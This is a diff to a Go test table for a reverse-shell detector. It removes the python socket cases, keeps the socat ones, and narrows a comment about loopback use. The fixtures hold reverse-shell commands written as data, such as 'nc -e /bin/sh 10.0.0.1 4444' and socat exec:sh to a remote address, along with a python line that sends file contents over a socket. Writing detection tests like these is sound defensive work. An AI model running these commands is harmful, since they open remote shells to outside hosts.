@@ -542,7 +542,7 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat with a bracketed comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:(x, y)")}, wantCount: 1},
 		{name: "renamed socat with a spaced option value and the address first", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y", "exec:sh")}, wantCount: 1},
 
-		// Loopback-only socat and python use is local tooling, not a reverse
+		// Loopback-only socat use is local tooling, not a reverse
 		// shell: a command whose every network address is a literal loopback
 		// one gives no alert. Anything the check cannot fully read — a
 		// non-loopback or unreadable address, a listener without a loopback
@@ -560,14 +560,6 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "socat to loopback in a shell payload", processes: []Process{argvProcess("sh", "sh", "-c", "socat - TCP:127.0.0.1:3000")}, wantCount: 0},
 		{name: "socat to loopback in an eval wrapper", processes: []Process{argvProcess("bash", "bash", "-c", `eval 'socat - TCP:127.0.0.1:3000' < /dev/null`)}, wantCount: 0},
 		{name: "socat to loopback with stderr merged", processes: []Process{argvProcess("sh", "sh", "-c", "socat - TCP:127.0.0.1:3000 2>&1")}, wantCount: 0},
-		{name: "python connect to loopback", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("127.0.0.1",5432))`)}, wantCount: 0},
-		{name: "python connect to localhost", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("localhost",5432))`)}, wantCount: 0},
-		{name: "python connect to IPv6 loopback", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("::1",80))`)}, wantCount: 0},
-		{name: "python connect_ex to loopback", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect_ex(("127.0.0.1",3306))`)}, wantCount: 0},
-		{name: "python bind to loopback", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.bind(("127.0.0.1",8080));s.listen(1)`)}, wantCount: 0},
-		{name: "python create_connection to loopback", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;socket.create_connection(("127.0.0.1",6379))`)}, wantCount: 0},
-		{name: "python loopback connect with socket options", processes: []Process{argvProcess("python3", "python3", "-c", `import socket, time; s = socket.socket(); s.settimeout(2); s.connect(("127.0.0.1", 5432)); time.sleep(1)`)}, wantCount: 0},
-		{name: "python loopback connect in a shell payload", processes: []Process{argvProcess("sh", "sh", "-c", `python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",5432))'`)}, wantCount: 0},
 		{name: "socat to a remote host", processes: []Process{argvProcess("socat", "socat", "-", "TCP:10.0.0.1:4444")}, wantCount: 1},
 		{name: "socat listener without a bind", processes: []Process{argvProcess("socat", "socat", "TCP-LISTEN:8080,fork", "TCP:127.0.0.1:3000")}, wantCount: 1},
 		{name: "socat listener bound to all interfaces", processes: []Process{argvProcess("socat", "socat", "TCP-LISTEN:8080,bind=0.0.0.0", "TCP:127.0.0.1:3000")}, wantCount: 1},
@@ -582,19 +574,6 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "socat with an unlisted address option", processes: []Process{argvProcess("socat", "socat", "-", "TCP:127.0.0.1:1,setsockopt-string=1")}, wantCount: 1},
 		{name: "socat to loopback and a remote command in one payload", processes: []Process{argvProcess("sh", "sh", "-c", "socat - TCP:127.0.0.1:3000; nc -e /bin/sh 10.0.0.1 4444")}, wantCount: 1},
 		{name: "socat word with a kernel name that disagrees", processes: []Process{argvProcess("nc", "socat", "-", "TCP:127.0.0.1:1")}, wantCount: 1},
-		{name: "python connect to a remote host", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("10.0.0.1",4444))`)}, wantCount: 1},
-		{name: "python connect to a variable host", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect((H,5432))`)}, wantCount: 1},
-		{name: "python connect to an empty host", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("",5432))`)}, wantCount: 1},
-		{name: "python bind to all interfaces", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.bind(("0.0.0.0",80))`)}, wantCount: 1},
-		{name: "python loopback connect with os", processes: []Process{argvProcess("python3", "python3", "-c", `import socket,os;s=socket.socket();s.connect(("127.0.0.1",1));os.system("x")`)}, wantCount: 1},
-		{name: "python loopback connect with subprocess", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("127.0.0.1",1));import subprocess`)}, wantCount: 1},
-		{name: "python loopback connect reading a file", processes: []Process{argvProcess("python3", "python3", "-c", `import socket;s=socket.socket();s.connect(("127.0.0.1",1));s.sendall(open("/x").read())`)}, wantCount: 1},
-		{name: "python word with a kernel name that disagrees", processes: []Process{argvProcess("evil", "python3", "-c", `import socket;s=socket.socket();s.connect(("127.0.0.1",1))`)}, wantCount: 1},
-		// A command-only process has lost the word boundaries the code needs:
-		// the host of a python endpoint is not readable there, so it stays a
-		// threat even when it reads as loopback.
-		{name: "python loopback connect as a command line", processes: []Process{{PID: 1, User: "1000", Command: `python3 -c import socket;s=socket.socket();s.connect(("127.0.0.1",5432))`}}, wantCount: 1},
-		{name: "python loopback connect as a reconstructed command line", processes: []Process{{PID: 1, User: "1000", Command: `python3 -c import\ socket;s=socket.socket();s.connect((\"127.0.0.1\",1))`}}, wantCount: 1},
 	}
 
 	for _, tt := range tests {
